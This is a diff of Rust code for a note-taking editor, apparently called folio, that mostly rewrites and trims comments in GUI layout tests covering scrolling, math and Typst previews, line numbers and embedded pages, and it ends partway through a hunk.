     buffer.set_redraw(true);
 }
 
-/// Where a stretch of a one-line buffer falls: its left edge and width.
+/// Returns the left edge and the width of the byte range `bytes` in a one-line
+/// buffer.
 fn span_extent(buffer: &Buffer, bytes: Range<usize>) -> Option<(f32, f32)> {
     let run = buffer.layout_runs().next()?;
     let mut glyphs = run
@@ -6870,9 +6739,8 @@ fn span_extent(buffer: &Buffer, bytes: Range<usize>) -> Option<(f32, f32)> {
     Some((left, right - left))
 }
 
-/// Where a place in a line that has been laid out is: how far across, and
-/// how far down the top of the row it is on. (The line may be on several
-/// rows; the end of it is the end of the last.)
+/// Returns the x position of `byte` and the top of its row in a laid-out line.
+/// Past the end, returns the end of the last row.
 fn place_in(buffer: &Buffer, byte: usize) -> Option<(f32, f32)> {
     let mut end = None;
     for run in buffer.layout_runs() {
@@ -6884,14 +6752,14 @@ fn place_in(buffer: &Buffer, byte: usize) -> Option<(f32, f32)> {
     end
 }
 
-/// Byte offset of a character position in a string.
+/// Returns the byte offset of character position `chars` in `text`.
 fn char_to_byte(text: &str, chars: usize) -> usize {
     text.char_indices()
         .nth(chars)
         .map_or(text.len(), |(byte, _)| byte)
 }
 
-/// Byte offset within a line of a column given in characters.
+/// Returns the byte offset within line `line` of character column `col`.
 fn byte_offset(rope: &Rope, line: usize, col: usize) -> usize {
     let start = line_start(rope, line);
     let end = (start + col).min(line_end(rope, line));
@@ -6908,7 +6776,7 @@ mod tests {
 
     static NO_OVERLAY: Overlay = Overlay::None;
 
-    /// Only the bundled face, so layout is the same on every machine.
+    /// Loads only the bundled fonts, for the same layout on every device.
     fn fonts() -> FontSystem {
         let mut db = glyphon::fontdb::Database::new();
         for face in betamax_fonts::ALL {
@@ -6925,7 +6793,8 @@ mod tests {
         )
     }
 
-    /// Sixty lines; every fifth is long enough to wrap in a narrow window.
+    /// Returns an editor with 60 lines. Every fifth line wraps in a narrow
+    /// window.
     fn editor() -> Editor {
         let text: Vec<String> = (1..=60)
             .map(|i| {
@@ -6969,17 +6838,16 @@ mod tests {
             font: "",
             font_size: 15.0,
             connected: true,
+            unsaved: false,
             smooth: true,
             other: None,
         }
     }
 
-    /// A window's worth of layout, with a renderer of its own.
     fn window(fonts: &mut FontSystem, width: u32, height: u32, scale: f32) -> Ui {
         Ui::new(fonts, Renderer::new(None, || {}), width, height, scale)
     }
 
-    /// The point in the window where the cursor is drawn.
     fn cursor_point(ui: &Ui, editor: &Editor) -> (f32, f32) {
         let (line, col) = editor.line_col();
         let byte = byte_offset(editor.rope(), line, col);
@@ -6999,7 +6867,6 @@ mod tests {
         let mut top = 0;
         let mut ui = window(&mut fonts, 700, 480, 1.0);
 
-        // Scrolled, on wrapped lines, at line ends, and at 2x scale.
         for (keys, scale) in [
             ("", 1.0),
             ("32G", 1.0),
@@ -7021,7 +6888,6 @@ mod tests {
         }
         assert!(top > 0, "the test must have scrolled");
 
-        // Outside the text area is not a click on the text.
         assert_eq!(ui.hit(10.0, 479.0, editor.rope()), None);
     }
 
@@ -7063,8 +6929,8 @@ mod tests {
         ui.layout(&mut fonts, &mut view(&mut editor, &mut top, true));
         assert_eq!((top, editor.line_col().0), (0, 0));
 
-        // The wheel moves the view by so much text, not by so many lines of
-        // the note: a line that wraps is several rows to go past.
+        // The wheel scrolls by rows of text, not note lines: a wrapped line is
+        // several rows.
         ui.scroll_lines(&mut fonts, &mut view(&mut editor, &mut top, true), 12);
         let after = top;
         assert!((4..12).contains(&after), "top is {after}");
@@ -7077,8 +6943,6 @@ mod tests {
         let (_, y) = cursor_point(&ui, &editor);
         assert!(y > ui.body_top && y < ui.body_top + ui.body_height);
 
-        // Scrolling back up past the cursor pulls it up with the view, and
-        // the layout that follows does not undo the scroll.
         editor.feed("8j");
         ui.layout(&mut fonts, &mut view(&mut editor, &mut top, true));
         ui.scroll_lines(&mut fonts, &mut view(&mut editor, &mut top, true), -40);
@@ -7086,7 +6950,6 @@ mod tests {
         assert_eq!((top, ui.pane.lift), (0, 0.0));
         assert!(editor.line_col().0 < 20, "the cursor came up with the view");
 
-        // Scrolling never goes past either end.
         ui.scroll_lines(&mut fonts, &mut view(&mut editor, &mut top, true), -5);
         assert_eq!(top, 0);
         ui.scroll_lines(&mut fonts, &mut view(&mut editor, &mut top, true), 1000);
@@ -7101,9 +6964,6 @@ mod tests {
         let mut ui = window(&mut fonts, 520, 400, 1.0);
         ui.layout(&mut fonts, &mut view(&mut editor, &mut top, true));
 
-        // Going down a line at a time, the cursor's row comes to rest at
-        // the foot of the window: the view has moved by what was needed,
-        // which is seldom a whole number of the lines above.
         let mut partly = false;
         for _ in 0..30 {
             editor.feed("j");
@@ -7123,7 +6983,6 @@ mod tests {
         }
         assert!(top > 0 && partly, "a line was left partly in view");
 
-        // And back up: the cursor's row at the top, no higher.
         for _ in 0..30 {
             editor.feed("k");
             ui.layout(&mut fonts, &mut view(&mut editor, &mut top, true));
@@ -7145,7 +7004,6 @@ mod tests {
         ui.layout(&mut fonts, &mut view(&mut editor, &mut top, true));
         assert!(!ui.is_gliding());
 
-        // Where the view is, in pixels, as far as these lines can say.
         let frames = |ui: &mut Ui, fonts: &mut FontSystem, editor: &mut Editor, top: &mut usize| {
             let mut places = Vec::new();
             for _ in 0..4000 {
@@ -7158,8 +7016,6 @@ mod tests {
             places
         };
 
-        // The wheel: there over several frames, each no further back than
-        // the one before, and the cursor kept in view.
         ui.scroll_lines(&mut fonts, &mut view(&mut editor, &mut top, true), 9);
         assert!(ui.is_gliding() && top == 0, "nothing has moved yet");
         let places = frames(&mut ui, &mut fonts, &mut editor, &mut top);
@@ -7170,8 +7026,6 @@ mod tests {
         assert!(y > ui.body_top && y < ui.body_top + ui.body_height);
         let rested = (top, ui.pane.lift);
 
-        // A cursor that goes a little way out of view is followed the same
-        // way; one that goes far is gone to at once.
         editor.feed("12j");
         let places = frames(&mut ui, &mut fonts, &mut editor, &mut top);
         assert!(places.len() > 3 && places[0] > rested);
@@ -7184,7 +7038,6 @@ mod tests {
         let places = frames(&mut ui, &mut fonts, &mut editor, &mut top);
         assert_eq!(places, [(0, 0.0)]);
 
-        // Where the settings say not to, it is there in one frame.
         editor.feed("G");
         ui.layout(&mut fonts, &mut view(&mut editor, &mut top, true));
         let mut jumps = view(&mut editor, &mut top, true);
@@ -7241,7 +7094,6 @@ mod tests {
         assert_eq!(shown[2], "some bold text");
         assert_eq!(shown[3], "   a task");
 
-        // Moving the cursor there turns that line back into source.
         editor.feed("2j");
         ui.layout(&mut fonts, &mut view(&mut editor, &mut top, true));
         let shown: Vec<&str> = ui
@@ -7252,7 +7104,6 @@ mod tests {
             .collect();
         assert_eq!((shown[0], shown[2]), ("Title", "some **bold** text"));
 
-        // With rendering off, everything is source.
         ui.layout(&mut fonts, &mut view(&mut editor, &mut top, false));
         assert!(ui.pane.lines.iter().all(|line| line.map.is_none()));
     }
@@ -7266,7 +7117,6 @@ mod tests {
         let mut ui = window(&mut fonts, 900, 400, 1.0);
         ui.layout(&mut fonts, &mut view(&mut editor, &mut top, true));
 
-        // Where a displayed column of a body line is on screen.
         let point = |ui: &Ui, row: usize, column: usize| {
             let run = ui
                 .pane
@@ -7275,15 +7125,16 @@ mod tests {
                 .find(|run| run.line_i == row)
                 .unwrap();
             let glyph = &run.glyphs[column];
-            // Just inside its left edge: a click on the right half of a
-            // character belongs to the gap after it.
+            // The right half of a character belongs to the next gap, so the
+            // point is just inside the left edge.
             (
                 ui.pane.body_left + glyph.x + 1.0,
                 ui.body_top + run.line_top + run.line_height / 2.0,
             )
         };
 
-        // The "b" of bold is the sixth character shown, the eighth written.
+        // The "b" of bold is the sixth character shown and the eighth in the
+        // source.
         let (x, y) = point(&ui, 2, 5);
         let line_start = text.find("some").unwrap();
         assert_eq!(
@@ -7291,7 +7142,6 @@ mod tests {
             Some(Target::Text(line_start + 7))
         );
 
-        // The box of a task is a checkbox, not text.
         let (x, y) = point(&ui, 3, 0);
         assert_eq!(
             ui.hit(x, y, editor.rope()),
@@ -7301,7 +7151,6 @@ mod tests {
         assert!(matches!(ui.hit(x, y, editor.rope()), Some(Target::Text(_))));
     }
 
-    /// A view of a note at `path`.
     fn view_of<'a>(path: &'a str, editor: &'a mut Editor, scroll_top: &'a mut usize) -> View<'a> {
         View {
             path,
@@ -7317,7 +7166,6 @@ mod tests {
         let mut top = 0;
         let mut ui = window(&mut fonts, 900, 500, 1.0);
 
-        // Before the pictures are made, math is shown as written.
         ui.layout(&mut fonts, &mut view(&mut editor, &mut top, true));
         assert!(ui.images.is_empty());
         assert_eq!(ui.pane.lines[2].text, "so $x^2$ and $\\frac{a}{b}$ here");
@@ -7331,7 +7179,6 @@ mod tests {
         );
         assert_eq!(ui.pane.lines[4].kind, LineKind::Picture { collapsed: 2 });
 
-        // The line with a fraction in it grew to hold it; the others did not.
         let height = |row: usize| {
             ui.pane
                 .body
@@ -7343,8 +7190,6 @@ mod tests {
         assert!(height(2) > height(0), "{} > {}", height(2), height(0));
         assert_eq!(height(7), height(0));
 
-        // Pictures in a line sit within that line, in the order written; the
-        // block's is in the middle of the column, below them.
         let row = ui
             .pane
             .body
@@ -7367,7 +7212,6 @@ mod tests {
         assert!((middle - (ui.pane.body_left + ui.pane.text_width / 2.0)).abs() <= 1.0);
         assert!(block.y >= line_bottom);
 
-        // A click on a picture lands on the math it stands for.
         let first = &ui.images[0];
         let at = (first.x + 2.0, first.y + first.picture.height as f32 / 2.0);
         let dollar = text.find('$').unwrap();
@@ -7376,9 +7220,6 @@ mod tests {
             Some(Target::Text(dollar))
         );
 
-        // With the cursor in the math, the line is shown as written, and
-        // the picture of it has a row of its own right under the line: what
-        // comes after is moved down, not covered.
         let below = |ui: &Ui| {
             ui.pane
                 .body
@@ -7414,7 +7255,6 @@ mod tests {
             ui.body_top + row.line_top + row.line_height,
         );
         assert!(preview.y >= row_top && preview.y + preview.picture.height as f32 <= row_bottom);
-        // The line after is a row further on, below the room.
         assert_eq!(ui.line_of(4), Some(3));
         assert_eq!(ui.row_of(3), Some(4));
         let after = ui
@@ -7425,18 +7265,14 @@ mod tests {
             .unwrap()
             .line_top;
         assert!(after >= row.line_top + row.line_height - 0.5 && after > before);
-        // A click in the room is a click on the line it belongs to.
         let click = ui.hit(preview.x + 2.0, preview.y + 2.0, editor.rope());
         assert_eq!(click, Some(Target::Text(text.find("so").unwrap())));
 
-        // And away from any math, there is no room.
         editor.feed("0");
         ui.layout_complete(&mut fonts, &mut view(&mut editor, &mut top, true));
         assert!(ui.pane.room.is_none());
         assert!(below(&ui) <= before, "what was moved down is back up");
 
-        // Math that cannot be typeset stays as written, and says why while
-        // the cursor is on it.
         let mut broken = editor_with("see $x^$ here\n\nend\n");
         broken.feed("f$");
         let mut top = 0;
@@ -7456,8 +7292,8 @@ mod tests {
         let mut top = 0;
         let mut ui = window(&mut fonts, 900, 400, 1.0);
 
-        // Read as LaTeX, this is a run of letters; read as Typst, a sum with
-        // its limits.
+        // The same math is a run of letters in LaTeX and a sum with limits in
+        // Typst.
         ui.layout_complete(&mut fonts, &mut view(&mut editor, &mut top, true));
         let as_latex = ui.images.first().map(|image| image.picture.clone());
 
@@ -7507,7 +7343,6 @@ mod tests {
         let mut ui = window(&mut fonts, 1200, 600, 1.0);
         ui.layout_complete(&mut fonts, &mut view_of("paper.typ", &mut editor, &mut top));
 
-        // Half the window is the source, half the pages.
         assert_eq!((ui.preview_left, ui.preview_width), (600.0, 600.0));
         assert!(ui.pane.body_left + ui.pane.text_width <= ui.preview_left);
         assert_eq!(
@@ -7533,7 +7368,6 @@ mod tests {
             "the pages are not the text"
         );
 
-        // The preview follows the cursor to the second page.
         assert_eq!(ui.preview_scroll, 0.0);
         editor.feed("G");
         ui.layout_complete(&mut fonts, &mut view_of("paper.typ", &mut editor, &mut top));
@@ -7543,18 +7377,15 @@ mod tests {
             ui.preview_scroll
         );
 
-        // The wheel moves the pages, within what there is of them.
         ui.scroll_preview(-1000.0);
         ui.layout_complete(&mut fonts, &mut view_of("paper.typ", &mut editor, &mut top));
         assert_eq!(ui.preview_scroll, 0.0);
 
-        // An error is reported in the pane, and the pages stay.
         editor.feed("o#nothing<Esc>");
         ui.layout_complete(&mut fonts, &mut view_of("paper.typ", &mut editor, &mut top));
         assert_eq!(ui.float_text.len(), 1);
         assert!(ui.images.iter().any(|image| image.x >= ui.preview_left));
 
-        // With the preview off, or in a narrow window, the source has it all.
         let mut alone = View {
             preview: false,
             ..view_of("paper.typ", &mut editor, &mut top)
@@ -7571,8 +7402,8 @@ mod tests {
     fn a_package_on_its_way_is_said_to_be_and_is_not_a_mistake() {
         use std::sync::{Mutex, mpsc::channel};
 
-        // What stands in for the registry keeps whoever asks waiting until
-        // it is let go, and then has nothing: no network is gone near.
+        // The fake registry blocks each fetch until `open` is dropped, and
+        // returns `NotFound` without network access.
         let kept = std::env::temp_dir().join(format!("folio-gui-packages-{}", std::process::id()));
         let (open, gate) = channel::<()>();
         let gate = Mutex::new(gate);
@@ -7585,9 +7416,9 @@ mod tests {
         let mut ui = Ui::new(&mut fonts, renderer, 1200, 600, 1.0);
         ui.set_fetching(true);
         let import = "#import \"@preview/hello:0.1.0\": greeting\n#greeting\n";
-        let waiting = "Fetching @preview/hello:0.1.0\u{2026}";
-        // (The compiler is on another thread, and says when it pleases:
-        // frames are laid out until one is as it is waited for.)
+        let waiting = "folio fetches @preview/hello:0.1.0\u{2026}";
+        // The compiler runs on another thread, so the test lays out frames
+        // until the expected one appears.
         let deadline = Instant::now() + Duration::from_secs(120);
         let patience = |what: &str| {
             assert!(Instant::now() < deadline, "{what} never said so");
@@ -7600,8 +7431,6 @@ mod tests {
                 .collect()
         };
 
-        // A Typst note that imports it: the pane says what is being
-        // fetched, where it would say what was wrong, and nothing is wrong.
         let (mut paper, mut top) = (editor_with(import), 0);
         while !floating(&ui).iter().any(|text| text == waiting) {
             patience("the pane");
@@ -7611,8 +7440,6 @@ mod tests {
         let preview = ui.renderer.preview("paper.typ").expect("compiled");
         assert!(preview.problems.is_empty(), "{:?}", preview.problems);
 
-        // A block of Typst in a note: the status line says so, and with the
-        // cursor in the block, so does the room its picture will have.
         let mut note = editor_with(&format!("top\n\n```typst\n{import}```\n\nend\n"));
         note.feed("3j");
         let said = |ui: &Ui| {
@@ -7631,8 +7458,6 @@ mod tests {
             "{status}"
         );
 
-        // It turns out not to be there. That is something wrong, and is
-        // said as that; nothing is being fetched any more.
         drop(open);
         ui.layout_complete(&mut fonts, &mut view(&mut note, &mut top, true));
         std::fs::remove_dir_all(&kept).ok();
@@ -7656,8 +7481,6 @@ mod tests {
             *place.expect("the page is in view")
         };
 
-        // A point of the window that is on a page is a point of the page,
-        // in the page's own points, whatever size the page is drawn at.
         let first = shown(&ui, 0);
         let per_pt = first.pixels_per_pt;
         assert!((per_pt - 568.0 / 595.276).abs() < 1e-3, "{per_pt}");
@@ -7669,15 +7492,12 @@ mod tests {
         assert_eq!(page, 0);
         assert!((across as f32 / 1000.0 - 100.0 / per_pt).abs() < 0.01);
         assert!((down as f32 / 1000.0 - 50.0 / per_pt).abs() < 0.01);
-        // Beside the page is not on it, and nor is the note's own text.
         assert_eq!(ui.hit(first.x - 4.0, first.y + 50.0, editor.rope()), None);
         assert!(matches!(
             ui.hit(ui.pane.body_left + 30.0, ui.body_top + 8.0, editor.rope()),
             Some(Target::Text(_))
         ));
 
-        // Where each paragraph stands on its page: found by putting the
-        // cursor in it, which the pages follow.
         let place_of = |ui: &mut Ui, fonts: &mut FontSystem, editor: &mut Editor, keys: &str| {
             let mut top = 0;
             editor.feed(keys);
@@ -7688,14 +7508,10 @@ mod tests {
         let hello = place_of(&mut ui, &mut fonts, &mut editor, "2j");
         let second = place_of(&mut ui, &mut fonts, &mut editor, "G");
         assert_eq!((hello.page, second.page), (0, 1));
-        // (And back to the top, to the heading's own words.)
         place_of(&mut ui, &mut fonts, &mut editor, "ggw");
         assert_eq!((editor.cursor(), ui.preview_scroll), (2, 0.0));
         assert_eq!(ui.take_written(), None, "nothing has been asked");
 
-        // A click just inside the first letter of the paragraph: it is
-        // asked where that was written, and the answer is there to take
-        // when it has been found.
         let first = shown(&ui, 0);
         let (x, y) = (
             first.x + (hello.x_pt + 0.5) * per_pt,
@@ -7710,14 +7526,11 @@ mod tests {
             Some(("paper.typ".to_owned(), text.find("Hello").unwrap()))
         );
         assert_eq!(ui.take_written(), None, "it is taken once");
-        // A click on the empty margin of the page leads nowhere.
         let (page, across, down) = on_page(&ui, &editor, first.x + 6.0, first.y + 6.0);
         ui.find_written(page, across, down);
         ui.wait_for_pictures(wait);
         assert_eq!(ui.take_written(), None);
 
-        // The pages are moved, by the wheel, to where the second page's
-        // paragraph is near the top of the pane, and it is clicked.
         ui.preview_scroll = 880.0;
         ui.layout_complete(&mut fonts, &mut view_of("paper.typ", &mut editor, &mut top));
         assert_eq!(ui.preview_scroll, 880.0);
@@ -7733,16 +7546,13 @@ mod tests {
         ui.wait_for_pictures(wait);
         let (_, byte) = ui.take_written().expect("found");
         assert_eq!(byte, text.find("Second").unwrap());
-        // The cursor is put there, as the application does it. The pages
-        // would follow a cursor that went there by itself, and bring its
-        // text further down the pane; but what was clicked on stays where
-        // it was clicked.
+        // The pages follow a cursor that moves by itself, so `hold_preview`
+        // keeps the clicked text in place.
         editor.set_cursor(byte);
         ui.hold_preview(editor.cursor());
         ui.layout_complete(&mut fonts, &mut view_of("paper.typ", &mut editor, &mut top));
         assert_eq!(editor.line_col().0, 4);
         assert_eq!(ui.preview_scroll, 880.0, "the pages stayed");
-        // When the cursor goes somewhere else, the pages follow it again.
         place_of(&mut ui, &mut fonts, &mut editor, "ggw");
         assert_eq!(ui.preview_scroll, 0.0);
         place_of(&mut ui, &mut fonts, &mut editor, "G");
@@ -7769,8 +7579,7 @@ mod tests {
         };
         ui.layout_complete(&mut fonts, &mut numbered);
         assert!(ui.pane.body_left >= without, "the text makes room");
-        // One number for each line that shows: the block of math is one
-        // picture, so its other lines have none.
+        // The math block is one picture, so its other lines have no number.
         let shown = |ui: &Ui| -> Vec<String> {
             ui.pane
                 .gutter
@@ -7779,14 +7588,12 @@ mod tests {
                 .collect()
         };
         assert_eq!(shown(&ui), ["1", "2", "3", "6", "7"]);
-        // Each is to the left of the text, level with its line.
         for (_, left_of, _) in &ui.pane.gutter {
             assert!(*left_of > 1.0 && *left_of < ui.pane.body_left);
         }
         let first_row = ui.pane.body.layout_runs().next().unwrap();
         assert!((ui.pane.gutter[0].2 - first_row.line_top).abs() < first_row.line_height);
 
-        // They go where the text goes when the side panel takes its place.
         let panel = Panel::default();
         let before = ui.pane.body_left;
         let mut beside = View {
@@ -7808,7 +7615,6 @@ mod tests {
         );
         drop(scene);
 
-        // Relative: the cursor's line by its number, the rest by distance.
         editor.feed("5j");
         let mut relative = View {
             numbers: Numbers::Relative,
@@ -7820,7 +7626,6 @@ mod tests {
 
     #[test]
     fn a_picture_in_the_vault_is_drawn_in_the_note() {
-        // A vault with one small picture in it.
         let vault = std::env::temp_dir().join(format!("folio-gui-test-{}", std::process::id()));
         std::fs::create_dir_all(vault.join("assets")).unwrap();
         let file = std::fs::File::create(vault.join("assets/dot.png")).unwrap();
@@ -7850,12 +7655,10 @@ mod tests {
         );
         std::fs::remove_dir_all(&vault).ok();
 
-        // One of its pixels to one of the screen's, at the left of the text.
         assert_eq!(ui.images.len(), 1);
         let image = &ui.images[0];
         assert_eq!((image.picture.width, image.picture.height), (24, 12));
         assert_eq!(image.x, ui.pane.body_left);
-        // The one that is not there stays as it was written.
         assert_eq!(ui.pane.lines[4].text, "![gone](../assets/none.png)");
     }
 
@@ -7897,13 +7700,10 @@ mod tests {
             "and under where the command starts"
         );
 
-        // With nothing to suggest, nothing is shown.
         ui.layout_complete(&mut fonts, &mut view(&mut editor, &mut top, true));
         assert!(ui.float_text.is_empty());
     }
 
-    /// The middle of the first thing on screen that a click would land on
-    /// as `wanted`.
     fn find(ui: &Ui, rope: &Rope, wanted: &Target) -> Option<(f32, f32)> {
         let targets = ui.overlay_targets.iter().chain(&ui.chrome_targets);
         let middles =
@@ -7932,7 +7732,6 @@ mod tests {
         ui.layout_complete(&mut fonts, &mut beside);
         let rope = editor.rope().clone();
 
-        // Its buttons, a heading, and a label are each something to click.
         for wanted in [
             Target::Command(Command::NewNote),
             Target::Command(Command::ManageNotes),
@@ -7946,17 +7745,14 @@ mod tests {
                 .unwrap_or_else(|| panic!("nowhere to click for {wanted:?}"));
             assert!(at.0 >= 0.0 && at.1 >= 0.0 && at.1 < 420.0);
         }
-        // What is in the panel is in the panel; the text beside it is text.
         let heading = find(&ui, &rope, &Target::Heading(4)).unwrap();
         assert!(heading.0 < ui.side_width);
         assert!(matches!(
             ui.hit(ui.pane.body_left + 4.0, ui.body_top + 4.0, &rope),
             Some(Target::Text(_))
         ));
-        // Between rows, and on a section's name, a click does nothing.
         assert_eq!(ui.hit(4.0, ui.side_list_top + 4.0, &rope), None);
 
-        // The wheel moves what is in it, as far as there is more to see.
         ui.scroll_side(1000.0);
         let mut again = View {
             panel: Some(&panel),
@@ -8012,8 +7808,6 @@ mod tests {
             "the width of a space was measured"
         );
 
-        // A typeface that is not there falls back to one that is, rather
-        // than showing nothing.
         let mut other = View {
             font: "No Such Typeface",
             ..view(&mut editor, &mut top, true)
@@ -8031,8 +7825,7 @@ mod tests {
         let mut ui = window(&mut fonts, 900, 400, 1.0);
         ui.layout_complete(&mut fonts, &mut view(&mut editor, &mut top, true));
 
-        // In the text, where the pointer is; the "b" of bold is shown at
-        // column 7 and written at column 9.
+        // The "b" of bold is at column 7 on screen and column 9 in the source.
         let run = ui
             .pane
             .body
@@ -8049,7 +7842,6 @@ mod tests {
             Some(text.find("bold").unwrap())
         );
 
-        // Past the edges, the nearest place in the text.
         assert_eq!(
             ui.hit_text(-50.0, at.1, editor.rope()),
             Some(text.find("second").unwrap())
@@ -8064,8 +7856,6 @@ mod tests {
         );
         assert!(ui.hit_text(at.0, 5000.0, editor.rope()).unwrap() >= text.find("third").unwrap());
 
-        // What is selected stays shown as it reads, not as it is written,
-        // except on the cursor's own line.
         editor.select(0, text.find("bold").unwrap());
         ui.layout_complete(&mut fonts, &mut view(&mut editor, &mut top, true));
         assert_eq!(ui.pane.lines[0].text, "first line of words");
@@ -8075,7 +7865,6 @@ mod tests {
         );
     }
 
-    /// What each number down the side says.
     fn numbers_shown(ui: &Ui) -> Vec<String> {
         let numbers = ui.pane.gutter.iter();
         numbers
@@ -8104,8 +7893,6 @@ mod tests {
         };
         ui.layout_complete(&mut fonts, &mut shown);
 
-        // Three rows under the block, which are no lines of the note: they
-        // have no numbers, and the lines after them keep theirs.
         assert_eq!(ui.pane.extras, [3, 4, 5]);
         let printed: Vec<&str> = ui.pane.lines[3..6]
             .iter()
@@ -8125,8 +7912,6 @@ mod tests {
         assert_eq!((ui.row_of(2), ui.row_of(3)), (Some(2), Some(6)));
         assert_eq!(numbers_shown(&ui), ["1", "2", "3", "4"]);
 
-        // A click on what was printed is a click on the block it is under;
-        // and the line after is where it is drawn, below it all.
         let row = |ui: &Ui, row: usize| {
             let run = ui
                 .pane
@@ -8145,8 +7930,6 @@ mod tests {
             ui.hit(ui.pane.body_left + 4.0, row(&ui, 6), editor.rope()),
             Some(Target::Text(text.find("after").unwrap()))
         );
-        // The cursor goes past it as past nothing: from the block's last
-        // line to the line after.
         editor.feed("2jj");
         let mut shown = View {
             outputs: &outputs,
@@ -8161,7 +7944,6 @@ mod tests {
             "the cursor is on its own line"
         );
 
-        // A great deal of output is cut short, and says so.
         let long = [Output {
             after: 2,
             text: (1..=40).map(|n| format!("line {n}\n")).collect(),
@@ -8178,8 +7960,7 @@ mod tests {
         let last = &ui.pane.lines[*ui.pane.extras.last().unwrap()].text;
         assert!(last.contains("25 more lines"), "{last}");
 
-        // When there is nothing to show, there are only the lines. (All
-        // that output had pushed the first line off the top.)
+        // Reset `top`: the long output moved the first line above the window.
         top = 0;
         let mut plain = View {
             outputs_version: 3,
@@ -8209,8 +7990,6 @@ mod tests {
             ..view(&mut editor, &mut top, true)
         };
         ui.layout_complete(&mut fonts, &mut both);
-        // The room under the first line, and the output under the block
-        // four lines on: rows 1 and 5 of seven.
         assert_eq!(ui.pane.extras, [1, 5]);
         assert_eq!(ui.pane.room.as_ref().map(|room| room.row), Some(1));
         assert_eq!(ui.pane.lines[5].text, "1");
@@ -8229,8 +8008,6 @@ mod tests {
         );
     }
 
-    /// What a block showed, with a page of it, under the block that ends on
-    /// a line.
     fn paged(after: usize, text: &str) -> [Output; 1] {
         [Output {
             after,
@@ -8254,13 +8031,10 @@ mod tests {
         };
         ui.layout_complete(&mut fonts, &mut shown);
 
-        // Under the block: what it printed, and then the room of its page.
         assert_eq!(ui.pane.extras, [3, 4]);
         assert_eq!(ui.pane.lines[3].text, "a table");
         assert_eq!(ui.pane.pages, [(4, "assets/run-1.html".to_owned(), 1)]);
         assert_eq!(ui.pane.lines[5].text, "after");
-        // What shows pages is told of the note, of the page, and of where
-        // its room is: in the only pane, which has the keys.
         let frame = ui.pages().clone();
         assert_eq!(frame.notes, ["a.md"]);
         let page = ("a.md".to_owned(), "assets/run-1.html".to_owned());
@@ -8275,14 +8049,11 @@ mod tests {
             ("a.md", "assets/run-1.html", 1)
         );
         assert_eq!((place.pane, place.keys, place.scrolls), (0, true, false));
-        // The room is as wide as a block of code is drawn, and a few lines
-        // tall until the page has said how tall it is.
         let tall = |place: &web::Place| place.room[3] - place.room[1];
         assert_eq!(place.room[0], ui.pane.body_left - 10.0);
         assert_eq!(place.room[2], ui.pane.body_left + ui.pane.text_width + 10.0);
         assert_eq!(tall(place), 4.0 * ui.line_px());
         assert_eq!(place.clip, ui.body_clip());
-        // It is below what was printed, and the line after is below it.
         let row = |ui: &Ui, row: usize| {
             let mut runs = ui.pane.body.layout_runs();
             let run = runs.find(|run| run.line_i == row).unwrap();
@@ -8290,10 +8061,7 @@ mod tests {
             (top, top + run.line_height)
         };
         assert!(row(&ui, 3).1 <= place.room[1] && place.room[3] <= row(&ui, 5).0);
-        // All of it is in view, so that is where the page's view goes.
         assert!(web::seen(place).is_some_and(|at| at.whole));
-        // And the room is marked: it is what is seen of a page that is
-        // out of sight, or not there yet.
         let marks = |ui: &Ui, place: &web::Place| {
             let quads = ui.quads.iter();
             let at = |quad: &&Quad| {
@@ -8305,7 +8073,6 @@ mod tests {
         };
         assert_eq!(marks(&ui, place), 1);
 
-        // The page says how tall it is: its room is that tall.
         assert!(ui.set_page_height("assets/run-1.html", 0, 206.0));
         assert!(!ui.set_page_height("assets/run-1.html", 0, 206.0));
         let mut shown = View {
@@ -8316,8 +8083,6 @@ mod tests {
         ui.layout_complete(&mut fonts, &mut shown);
         let place = &ui.pages().places[0];
         assert_eq!((tall(place), place.scrolls), (206.0, false));
-        // One taller than most of the pane has six tenths of the pane, and
-        // scrolls in that.
         ui.set_page_height("assets/run-1.html", 0, 5000.0);
         let mut shown = View {
             outputs: &outputs,
@@ -8329,8 +8094,6 @@ mod tests {
         assert_eq!(tall(place), (ui.body_height * 0.6).round());
         assert!(place.scrolls);
 
-        // With a menu up, the room is where it was, and it is said that
-        // the note is covered.
         let room = place.room;
         let menu = Overlay::Menu(Menu::new());
         let mut under = View {
@@ -8343,7 +8106,6 @@ mod tests {
         assert!(ui.pages().covered);
         assert_eq!(ui.pages().places[0].room, room);
 
-        // Without a page, what a block printed is all there is under it.
         let plain = [Output {
             page: None,
             ..outputs[0].clone()
@@ -8380,14 +8142,10 @@ mod tests {
         let before = ui.pages().places[0].room;
         assert_eq!(before[3] - before[1], 200.0);
 
-        // The wheel moves the note by two lines: the room goes with it,
-        // to the pixel.
         turn(&mut ui, 2);
         let after = ui.pages().places[0].room;
         assert_eq!(before[1] - after[1], 2.0 * ui.line_px());
         assert_eq!(before[3] - after[3], 2.0 * ui.line_px());
-        // Further, and its top is above the pane: the view of the page is
-        // what is left of the room, with that much cut off its top.
         turn(&mut ui, 5);
         let place = &ui.pages().places[0];
         assert!(place.room[1] < place.clip[1] && place.room[3] > place.clip[1]);
@@ -8396,8 +8154,6 @@ mod tests {
         assert_eq!(at.cut, place.clip[1] - place.room[1].round());
         assert_eq!(at.height as f32, place.room[3].round() - place.clip[1]);
         assert!(!at.whole);
-        // Past it altogether, there is no room laid out; but the page is
-        // still one of the note's, to be come back to.
         turn(&mut ui, 20);
         assert!(ui.pages().places.is_empty());
         assert_eq!(ui.pages().pages.len(), 1);
@@ -8430,8 +8186,8 @@ mod tests {
                 (other.outputs, other.outputs_version) = (&outputs, 1);
             }
             ui.layout(&mut fonts, &mut split);
-            // The other pane is laid out first; the one with the keys is
-            // on the side the workspace says.
+            // The other pane is laid out first, so its room comes first in
+            // `places`.
             let places = &ui.pages().places;
             let [theirs, mine] = places.as_slice() else {
                 panic!("not two rooms: {places:?}")
@@ -8441,7 +8197,6 @@ mod tests {
                 (mine.pane, theirs.pane),
                 (usize::from(left), usize::from(!left))
             );
-            // Each room is in its own pane's stretch of the window.
             for place in [theirs, mine] {
                 assert!(place.clip[0] <= place.room[0] && place.room[2] <= place.clip[2]);
                 assert!(web::seen(place).is_some());
@@ -8452,8 +8207,8 @@ mod tests {
             };
             assert!(left_pane.clip[2] < right_pane.clip[0]);
         }
-        // A page says how tall it is in the pane it is in: the same page
-        // in the other pane, at another width, may be another height.
+        // Page height is per pane: the same page at another pane width can have
+        // another height.
         ui.set_page_height("assets/run-1.html", 1, 200.0);
         let shown = View {
             outputs: &outputs,
@@ -8502,12 +8257,9 @@ mod tests {
             ..view(&mut editor, &mut top, true)
         };
         ui.layout_complete(&mut fonts, &mut typing);
-        // The list is under the line being typed, and so over the room of
-        // the page: no view is wanted there while it is.
